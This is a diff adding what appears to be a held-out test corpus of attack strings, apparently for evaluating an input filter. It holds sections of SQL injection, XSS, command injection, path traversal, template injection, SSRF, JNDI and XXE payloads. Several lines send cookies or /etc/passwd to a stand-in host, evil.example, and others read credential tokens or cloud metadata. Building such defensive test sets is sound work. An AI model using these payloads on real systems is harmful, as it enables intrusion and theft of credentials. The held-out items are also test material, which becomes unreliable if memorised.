@@ -1,0 +1,131 @@
+# Second held-out attack corpus.
+# Written after the fixes that followed the first held-out run, and run exactly once.
+# Nothing was changed in response to its result. Same format as attacks.txt.
+
+## sqli
+' OR 1 --
+1' ORDER BY 3--+
+' AND 1=2 UNION SELECT 1,2,3--
+1 AND (SELECT 1 FROM dual)=1
+'; EXEC sp_configure 'show advanced options',1--
+1' AND (SELECT SUBSTRING(@@version,1,1))='M'--
+' RLIKE (SELECT (CASE WHEN (1=1) THEN 0x61 ELSE 0x28 END))--
+1' AND MAKE_SET(1=1,1)--
+1' OR '1'='1' LIMIT 1 OFFSET 1--
+-1 OR 3*2*1=6
+1 OR 2+2=4
+'=''or'
+' or ''-'
+'-'
+1' AND LENGTH(database())>3--
+1' AND ORD(MID((SELECT IFNULL(CAST(username AS CHAR),0x20) FROM users LIMIT 0,1),1,1))>64--
+' UNION SELECT NULL FROM dual--
+1;SELECT/**/SLEEP(5)
+1'/**/OR/**/'1'='1
+1'%0aOR%0a'1'='1
+1 HAVING 1=1
+1' GROUP BY columnnames HAVING 1=1--
+' OR username IS NOT NULL OR username = '
+1 AND 1=0 UNION ALL SELECT table_name,2 FROM information_schema.tables
+1' AND 3133=CAST((CHR(113)||CHR(120)) AS NUMERIC)--
+'; COPY (SELECT '') TO PROGRAM 'id'--
+1; ATTACH DATABASE '/var/www/x.php' AS x--
+' OR 1=1 INTO OUTFILE '/tmp/x'--
+
+## xss
+<img/src=x onerror=alert(1)>
+<svg><script>alert(1)</script></svg>
+<a href=javas&#99;ript:alert(1)>x</a>
+<audio src=x onerror=alert(1)>
+<body onpageshow=alert(1)>
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<a onmouseover=alert(1)>x</a>
+"><svg/onload=alert(1)//
+<iframe srcdoc="<script>alert(1)</script>">
+<base href=//evil.example/>
+<meta http-equiv=refresh content="0;url=javascript:alert(1)">
+'-alert(1)-'
+\';alert(1)//
+</script><script>alert(1)</script>
+<img src=x onerror=window['al'+'ert'](1)>
+<svg onload=setTimeout('ale'+'rt(1)')>
+javascript://%0aalert(1)
+<img src=x onerror=fetch('//evil.example/'+document.cookie)>
+<script>new Image().src='//evil.example/?c='+document.cookie</script>
+<div onclick="location='//evil.example'">x</div>
+<img src=`x`onerror=alert(1)>
+<svg><a xlink:href="javascript:alert(1)"><text>x</text></a></svg>
+<button formaction=javascript:alert(1)>x</button>
+
+## cmdi
+;id
+|id
+; uname -a
+&& dir
+| net user
+; cat /etc/issue
+a; ping -c 3 127.0.0.1
+; echo $(whoami)
+; touch /tmp/pwned
+;wget${IFS}http://evil.example/x
+| base64 /etc/passwd
+& whoami /all
+; /bin/cat /etc/passwd
+x|nslookup evil.example
+x; curl -d @/etc/passwd http://evil.example/
+$(sleep 5)
+`sleep 5`
+
+## traversal and file access
+..;/..;/etc/passwd
+/..%2f..%2fetc/passwd
+..%5c..%5cwindows%5cwin.ini
+/etc/shadow%00
+....\\....\\boot.ini
+%252e%252e%252fetc%252fpasswd
+/proc/self/cmdline
+C:/Windows/System32/drivers/etc/hosts
+\\\\evil.example\\share\\x
+../../../../../../../../etc/group
+/var/run/secrets/kubernetes.io/serviceaccount/token
+@path /api/v1/..%2f..%2fadmin/config
+@path /images/..%c0%af..%c0%afetc/passwd
+
+## ssti and code
+{% for x in ().__class__.__base__.__subclasses__() %}{{x}}{% endfor %}
+${{7*7}}
+{{''|attr('__class__')}}
+<%= system('id') %>
+{{_self.env.registerUndefinedFilterCallback("exec")}}
+${"freemarker.template.utility.Execute"?new()("id")}
+#{T(java.lang.Runtime).getRuntime().exec('id')}
+{{get_flashed_messages.__globals__['os'].popen('id').read()}}
+require("fs").readFileSync("/etc/passwd")
+this.constructor.constructor("return process")().exit()
+import('child_process').then(m=>m.execSync('id'))
+
+## ssrf
+http://169.254.169.254.nip.io/
+http://[0:0:0:0:0:ffff:127.0.0.1]/
+http://127.0.0.1#@evil.example/
+http://evil.example@127.0.0.1/
+http://0177.0.0.1/
+http://127.1/admin
+http://instance-data/latest/meta-data/
+http://169.254.170.2/v2/credentials/
+
+## other
+{"$gte":""}
+@name user[$ne]
+@query __proto__[isAdmin]=true
+${jndi:ldap://127.0.0.1:1389/a}
+${jndi:${lower:l}${lower:d}a${lower:p}://x.example/a}
+@query q=%0d%0aX-Forwarded-Host:%20evil.example
+a:1:{i:0;O:8:"stdClass":0:{}}
+{"rce":"_$$ND_FUNC$$_function (){ }()"}
+*)(|(objectclass=*
+admin*)((|userPassword=*)
+' or 1=1 or 'a'='a
+<!DOCTYPE x [<!ENTITY % a SYSTEM "file:///etc/hostname">%a;]>
+<?xml version="1.0"?><!DOCTYPE x SYSTEM "http://evil.example/x.dtd"><x/>
